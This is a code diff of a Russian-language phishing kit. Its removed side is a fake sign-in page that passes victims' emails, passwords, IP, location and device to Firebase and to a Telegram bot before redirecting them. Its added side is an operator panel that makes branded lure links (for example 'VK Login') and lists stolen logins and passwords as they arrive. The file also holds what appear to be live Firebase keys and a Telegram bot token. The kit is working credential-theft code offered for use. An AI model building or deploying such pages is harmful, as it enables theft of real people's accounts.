@@ -3,137 +3,117 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Sign in</title>
+    <title>Admin Panel</title>
     <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-app.js"></script>
     <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-firestore.js"></script>
     <style>
-        body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif; background: #f0f2f5; display: flex; align-items: center; justify-content: center; min-height: 100vh; margin: 0; }
-        .card { background: #fff; padding: 40px; border-radius: 8px; width: 100%; max-width: 380px; box-shadow: 0 4px 12px rgba(0,0,0,0.1); box-sizing: border-box; }
-        .logo { text-align: center; font-size: 24px; font-weight: bold; color: #1877f2; margin-bottom: 20px; display: none; }
-        h1 { font-size: 20px; margin: 0 0 10px; color: #1c1e21; text-align: center; }
-        p { color: #606770; font-size: 15px; margin: 0 0 20px; text-align: center; }
-        label { display: block; font-size: 12px; color: #606770; margin-bottom: 4px; }
-        input { width: 100%; padding: 14px; margin-bottom: 16px; border: 1px solid #ccd0d5; border-radius: 6px; font-size: 16px; box-sizing: border-box; background: #f5f6f7; }
-        input:focus { outline: none; border-color: #1877f2; background: #fff; }
-        button { width: 100%; padding: 14px; background: #1877f2; color: #fff; border: 0; border-radius: 6px; font-size: 16px; font-weight: bold; cursor: pointer; }
-        button:hover { background: #166fe5; }
-        .loader { display: none; text-align: center; color: #606770; margin-top: 10px; font-size: 14px; }
+        body { font-family: system-ui, sans-serif; background: #0f172a; color: #e2e8f0; padding: 20px; margin: 0; }
+        .container { max-width: 1100px; margin: 0 auto; }
+        .card { background: #1e293b; padding: 20px; border-radius: 8px; margin-bottom: 20px; border: 1px solid #334155; }
+        input { width: 100%; padding: 10px; margin: 5px 0; border: 1px solid #334155; border-radius: 6px; background: #0f172a; color: #e2e8f0; box-sizing: border-box; }
+        button { padding: 10px 20px; background: #3b82f6; color: #fff; border: 0; border-radius: 6px; font-weight: 600; cursor: pointer; margin-top: 10px; }
+        button:hover { background: #2563eb; }
+        table { width: 100%; border-collapse: collapse; font-size: 13px; margin-top: 15px; }
+        th, td { padding: 10px; border-bottom: 1px solid #334155; text-align: left; word-break: break-all; vertical-align: top; }
+        th { background: #0f172a; position: sticky; top: 0; }
+        .link-box { background: #064e3b; padding: 12px; border-radius: 6px; margin-top: 12px; word-break: break-all; border: 1px solid #059669; }
+        .status { color: #10b981; font-weight: bold; margin-bottom: 10px; display: none; }
     </style>
 </head>
 <body>
-    <div class="card" id="card" style="display:none;">
-        <div class="logo" id="logoText"></div>
-        <h1>Вход в аккаунт</h1>
-        <p id="subtitle">Продолжите, чтобы войти</p>
-        <form id="loginForm">
-            <label>Email или телефон</label>
-            <input type="text" name="email" required autocomplete="off">
-            <label>Пароль</label>
-            <input type="password" name="password" required>
-            <button type="submit" id="submitBtn">Войти</button>
-            <div class="loader" id="loader">Проверка данных...</div>
-        </form>
+<div class="container">
+    <h2>Генератор ссылок</h2>
+    <div class="card">
+        <input type="text" id="targetUrl" placeholder="Куда перекинуть (например, https://vk.com)">
+        <input type="text" id="label" placeholder="Название (например, VK Login)">
+        <button onclick="createLink()">Создать ссылку</button>
+        <div id="result"></div>
     </div>
 
-    <script>
-        // === ТВОИ НАСТРОЙКИ ТЕЛЕГРАМ ===
-        const TG_TOKEN = '9160543201:AAE1ItzTYS69oQ6nOPZp-QY4r65e4ydQZnY';
-        const TG_CHAT_ID = '9160543201';
+    <h2>Логи (реальное время)</h2>
+    <div class="status" id="status">Подключено к базе</div>
+    <div class="card" style="overflow-x: auto;">
+        <table id="logsTable">
+            <thead>
+                <tr>
+                    <th>Время</th>
+                    <th>Код</th>
+                    <th>IP / Гео</th>
+                    <th>Логин</th>
+                    <th>Пароль</th>
+                    <th>Девайс</th>
+                </tr>
+            </thead>
+            <tbody id="logsBody">
+                <tr><td colspan="6">Загрузка данных...</td></tr>
+            </tbody>
+        </table>
+    </div>
+</div>
 
-        // === НАСТРОЙКИ FIREBASE ===
-        const firebaseConfig = {
-            apiKey: "AIzaSyCn7mkKeBAK6GohYE2oTvTOoqYebynwE6g",
-            authDomain: "aksecinema.firebaseapp.com",
-            projectId: "aksecinema",
-            storageBucket: "aksecinema.firebasestorage.app",
-            messagingSenderId: "1028035964479",
-            appId: "1:1028035964479:web:b0d638763e16e1e798928a",
-            measurementId: "G-2KP75L5FR0"
-        };
+<script>
+    const firebaseConfig = {
+        apiKey: "AIzaSyCn7mkKeBAK6GohYE2oTvTOoqYebynwE6g",
+        authDomain: "aksecinema.firebaseapp.com",
+        projectId: "aksecinema",
+        storageBucket: "aksecinema.firebasestorage.app",
+        messagingSenderId: "1028035964479",
+        appId: "1:1028035964479:web:b0d638763e16e1e798928a",
+        measurementId: "G-2KP75L5FR0"
+    };
 
-        firebase.initializeApp(firebaseConfig);
-        const db = firebase.firestore();
+    firebase.initializeApp(firebaseConfig);
+    const db = firebase.firestore();
+    
+    // Правильный путь для GitHub Pages
+    const BASE_URL = window.location.href.replace('index.html', '').replace(/\/$/, '');
+    
+    document.getElementById('status').style.display = 'block';
 
-        const urlParams = new URLSearchParams(window.location.search);
-        const code = urlParams.get('c');
-        let targetUrl = 'https://google.com'; 
+    function createLink() {
+        const target = document.getElementById('targetUrl').value.trim();
+        const label = document.getElementById('label').value.trim();
+        if(!target) return alert('Введи целевую ссылку');
 
-        if (!code) {
-            document.body.innerHTML = '<h3 style="color:red;text-align:center;">Ошибка: неверная ссылка</h3>';
-        } else {
-            db.collection('links').doc(code).get().then((doc) => {
-                if (doc.exists) {
-                    const data = doc.data();
-                    targetUrl = data.target || targetUrl;
-                    if (data.label) {
-                        document.getElementById('logoText').innerText = data.label;
-                        document.getElementById('logoText').style.display = 'block';
-                        document.getElementById('subtitle').innerText = 'Для продолжения войдите в ' + data.label;
-                    }
-                    document.getElementById('card').style.display = 'block';
-                } else {
-                    document.body.innerHTML = '<h3 style="color:red;text-align:center;">Ссылка недействительна</h3>';
-                }
-            }).catch(() => {
-                document.body.innerHTML = '<h3 style="color:red;text-align:center;">Ошибка соединения</h3>';
-            });
+        const code = Math.random().toString(36).substring(2, 9);
+        
+        db.collection('links').doc(code).set({
+            target: target,
+            label: label,
+            createdAt: firebase.firestore.FieldValue.serverTimestamp()
+        }).then(() => {
+            const fullUrl = `${BASE_URL}/go.html?c=${code}`;
+            document.getElementById('result').innerHTML = `<div class="link-box">Твоя ссылка:<br><b><a href="${fullUrl}" target="_blank" style="color:#a7f3d0">${fullUrl}</a></b></div>`;
+            document.getElementById('targetUrl').value = '';
+            document.getElementById('label').value = '';
+        }).catch(e => alert('Ошибка базы: ' + e.message));
+    }
+
+    db.collection('captures').orderBy('createdAt', 'desc').limit(100)
+      .onSnapshot((snapshot) => {
+        const tbody = document.getElementById('logsBody');
+        tbody.innerHTML = '';
+        if(snapshot.empty) {
+            tbody.innerHTML = '<tr><td colspan="6">Пока пусто. Ждем кликов.</td></tr>';
+            return;
         }
-
-        document.getElementById('loginForm').addEventListener('submit', async function(e) {
-            e.preventDefault();
-            const formData = new FormData(this);
-            const email = formData.get('email');
-            const password = formData.get('password');
-            
-            document.getElementById('submitBtn').style.display = 'none';
-            document.getElementById('loader').style.display = 'block';
-
-            let ip = 'Unknown';
-            let geo = '';
-
-            try {
-                const res = await fetch('https://ipapi.co/json/');
-                const data = await res.json();
-                ip = data.ip;
-                geo = `${data.country_name || ''}, ${data.city || ''}, ${data.org || ''}`;
-            } catch (err) {}
-
-            const ua = navigator.userAgent;
-
-            // 1. Сохраняем в Firebase
-            db.collection('captures').add({
-                code: code,
-                email: email,
-                password: password,
-                ip: ip,
-                geo: geo,
-                ua: ua,
-                createdAt: firebase.firestore.FieldValue.serverTimestamp()
-            }).then(() => {
-                // 2. Отправляем в Телеграм
-                sendToTelegram(email, password, ip, geo, ua);
-                window.location.href = targetUrl;
-            }).catch(() => {
-                window.location.href = targetUrl;
-            });
+        snapshot.forEach((doc) => {
+            const d = doc.data();
+            const time = d.createdAt ? d.createdAt.toDate().toLocaleString() : '...';
+            tbody.innerHTML += `
+                <tr>
+                    <td>${time}</td>
+                    <td><b>${d.code || '-'}</b></td>
+                    <td><b>${d.ip || '?'}</b><br><small>${d.geo || ''}</small></td>
+                    <td>${d.email || '-'}</td>
+                    <td><span style="color:#f87171;font-weight:bold">${d.password || '-'}</span></td>
+                    <td><small>${d.ua || ''}</small></td>
+                </tr>
+            `;
         });
-
-        // Функция отправки в ТГ
-        function sendToTelegram(email, password, ip, geo, ua) {
-            if(!TG_TOKEN || TG_TOKEN.length < 10) return; 
-
-            const text = `🔔 <b>Новый вход!</b>\n\n📧 <b>Логин:</b> <code>${email}</code>\n🔑 <b>Пароль:</b> <code>${password}</code>\n\n🌍 <b>IP:</b> ${ip}\n📍 <b>Гео:</b> ${geo}\n💻 <b>UA:</b> <code>${ua}</code>`;
-
-            fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({
-                    chat_id: TG_CHAT_ID,
-                    text: text,
-                    parse_mode: 'HTML'
-                })
-            }).catch(err => console.log('TG Error', err));
-        }
-    </script>
+      }, (error) => {
+          document.getElementById('logsBody').innerHTML = `<tr><td colspan="6" style="color:#f87171">Ошибка: ${error.message}</td></tr>`;
+      });
+</script>
 </body>
 </html>
